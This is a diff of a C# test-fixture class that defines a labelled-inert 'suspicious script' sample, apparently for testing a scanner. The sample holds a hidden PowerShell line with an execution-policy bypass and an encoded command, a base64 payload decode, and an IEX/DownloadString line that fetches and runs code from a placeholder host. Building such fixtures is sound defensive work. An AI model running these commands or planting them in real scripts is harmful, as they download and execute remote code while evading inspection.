@@ -24,6 +24,7 @@ public static class TestSamples
     public static byte[] SuspiciousScript => Encoding.UTF8.GetBytes(
         "# Échantillon de test UPLINE (inerte)\n" +
         "powershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand VABlAHMAdAAgAFUAUABMAEkATgBFACAAaQBuAGUAcgB0AGUAIAB1AG4AaQBxAHUAZQBtAGUAbgB0ACAAcABvAHUAcgAgAGwAZQBzACAAdABlAHMAdABzAA==\n" +
+        "$p = [Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($payload))\n" +
         "IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a.ps1')\n");
 
     public static string CreateTempDirectory()
